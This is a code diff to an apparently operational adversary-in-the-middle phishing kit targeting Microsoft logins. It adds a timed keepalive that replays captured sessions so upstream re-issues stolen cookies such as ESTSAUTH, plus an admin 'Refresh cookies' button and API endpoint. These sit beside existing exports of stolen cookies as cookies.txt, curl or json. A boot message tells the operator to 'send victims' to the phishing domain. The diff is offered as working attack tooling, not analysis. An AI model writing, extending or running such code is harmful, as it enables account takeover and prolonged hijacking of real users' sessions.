@@ -118,6 +118,47 @@ engine.on('sessions', (list) => {
 });
 engine.on('cert', (c) => console.log(`${ts()} [cert] installed ${c && c.domain}`));
 
+// ---------------------------------------------------------------- keepalive
+// A captured jar dies on Microsoft's clock even when the browser cookie lives
+// for hours: ESTSAUTH is ~24h and only slides when the app is actually used.
+// Hitting each ready session through the proxy on a timer makes upstream
+// re-issue the cookies, which the relay snapshots back into the session - so the
+// jar stays usable for as long as the account allows, without a browser.
+//
+// SABLE_KEEPALIVE_MS=0 disables it; 1800000 (30 min) is the suggested value.
+const KEEPALIVE_MS = Number(process.env.SABLE_KEEPALIVE_MS || process.env.AITM_KEEPALIVE_MS) || 0;
+const KEEPALIVE_WINDOW_MS = 7 * 24 * 60 * 60 * 1000;
+let keepaliveBusy = false;
+
+async function keepWarm() {
+  if (keepaliveBusy) return;
+  keepaliveBusy = true;
+  try {
+    const cutoff = Date.now() - KEEPALIVE_WINDOW_MS;
+    const list = withReady(engine.listSessions(500, 0))
+      .filter((s) => s.ready && (s.last_seen || 0) >= cutoff);
+    for (const s of list) {
+      try {
+        const r = await engine.refreshSession(s.id);
+        console.log(`${ts()} [keepalive] ${s.id} -> ${r.status}`);
+      } catch (e) {
+        console.log(`${ts()} [keepalive] ${s.id} failed: ${e.message}`);
+      }
+      await new Promise((r) => setTimeout(r, 1500));
+    }
+    if (list.length) console.log(`${ts()} [keepalive] refreshed ${list.length} session(s)`);
+  } finally {
+    keepaliveBusy = false;
+  }
+}
+
+function startKeepalive() {
+  if (!KEEPALIVE_MS) return;
+  console.log(`${ts()} [boot] keepalive every ${Math.round(KEEPALIVE_MS / 1000)}s`);
+  setTimeout(keepWarm, 20000).unref();
+  setInterval(keepWarm, KEEPALIVE_MS).unref();
+}
+
 // ---------------------------------------------------------------- admin UI
 
 // AUTO-LIVE claim ledger: sessionId -> { viewer, at }. In-memory on purpose.
@@ -1174,6 +1215,7 @@ body{-webkit-tap-highlight-color:transparent}
     $('#drawerFoot').innerHTML =
       '<button class="btn" data-live="' + escx(d.id) + '">' + ic('external', 14) + 'Open live session</button>' +
       '<button class="btn ghost" data-copy-live="' + escx(d.id) + '" title="Copy the injector link and paste it in the browser container you want">' + ic('copy', 14) + 'Copy live link</button>' +
+      '<button class="btn ghost" data-refresh="' + escx(d.id) + '" title="Hit the app from the server so Microsoft re-issues the session cookies (keeps the capture alive)">' + ic('clock', 14) + 'Refresh cookies</button>' +
       '<a class="btn ghost" href="/api/export/' + escx(d.id) + '?format=cookies.txt"><span class="ic">' + ic('download', 14) + '</span>cookies.txt</a>' +
       '<a class="btn ghost" href="/api/export/' + escx(d.id) + '?format=curl"><span class="ic">' + ic('terminal', 14) + '</span>curl</a>' +
       '<a class="btn ghost" href="/api/export/' + escx(d.id) + '?format=json"><span class="ic">' + ic('braces', 14) + '</span>json</a>' +
@@ -1229,6 +1271,16 @@ body{-webkit-tap-highlight-color:transparent}
       copy(r.url, 'Live link copied');
       toast('Paste it in the container you want', 'ok', (r.cookieCount || 0) + ' cookies · valid ' + Math.round((r.expiresInMs || 0) / 1000) + 's');
     } catch (e) { toast('Copy live link failed', 'bad', e.message); }
+  }
+  async function refreshCookies(id) {
+    try {
+      toast('Refreshing cookies…', 'ok', String(id).slice(0, 8));
+      var r = await api('/api/refresh/' + encodeURIComponent(id), { method: 'POST' });
+      toast(r.ok ? 'Cookies refreshed' : 'Refresh answered ' + r.status, r.ok ? 'ok' : 'warn', '+' + (r.added || 0) + ' cookie(s)');
+      await refreshSessions();
+      if (S.drawer === id) openSession(id);
+      lastSig = ''; render(true);
+    } catch (e) { toast('Refresh failed', 'bad', e.message); }
   }
   async function openBrowser(id) {
     try {
@@ -1315,6 +1367,7 @@ body{-webkit-tap-highlight-color:transparent}
     var tab = t.closest && t.closest('[data-tab]'); if (tab && S.drawer) { S.tab = tab.dataset.tab; openSession(S.drawer); return; }
     var nv = t.closest && t.closest('[data-nav]'); if (nv && window.innerWidth <= 900) closeSidebar();
     var go = t.closest && t.closest('[data-go]'); if (go) { if (window.innerWidth <= 900) closeSidebar(); location.hash = '#/' + go.dataset.go; return; }
+    var refreshBtn = t.closest && t.closest('[data-refresh]'); if (refreshBtn) { ev.preventDefault(); return refreshCookies(refreshBtn.dataset.refresh); }
     var copyLiveBtn = t.closest && t.closest('[data-copy-live]'); if (copyLiveBtn) { ev.preventDefault(); return copyLive(copyLiveBtn.dataset.copyLive); }
     var live = t.closest && t.closest('[data-live]'); if (live) { ev.preventDefault(); return openLive(live.dataset.live); }
     var sbb = t.closest && t.closest('[data-sb]'); if (sbb) { ev.preventDefault(); return openBrowser(sbb.dataset.sb); }
@@ -1669,6 +1722,14 @@ const admin = http.createServer(async (req, res) => {
       return json(r);
     } catch (err) { return json({ error: err.message }, 400); }
   }
+  if (u.pathname.startsWith('/api/refresh/')) {
+    const id = decodeURIComponent(u.pathname.slice('/api/refresh/'.length));
+    try {
+      const r = await engine.refreshSession(id);
+      console.log(`${ts()} [admin] refresh ${id} -> ${r.status} (+${r.added})`);
+      return json(r);
+    } catch (err) { return json({ error: err.message }, 400); }
+  }
   // Isolated session browser (BitM)
   if (u.pathname === '/api/session-browsers.json') return json(sb.list());
   if (u.pathname.startsWith('/api/session-browser/')) {
@@ -1855,6 +1916,7 @@ function startCertRenewal() {
     console.log(`${ts()} [boot] live-session injector port = ${setup.livePort || 'ephemeral'} (firewall it for remote opens)`);
   });
   console.log(`${ts()} [boot] ready - send victims to https://${setup.baseDomain}/?l=...`);
+  startKeepalive();
 })().catch((err) => {
   console.error(`${ts()} [FATAL] ${err.stack || err.message}`);
   process.exit(1);
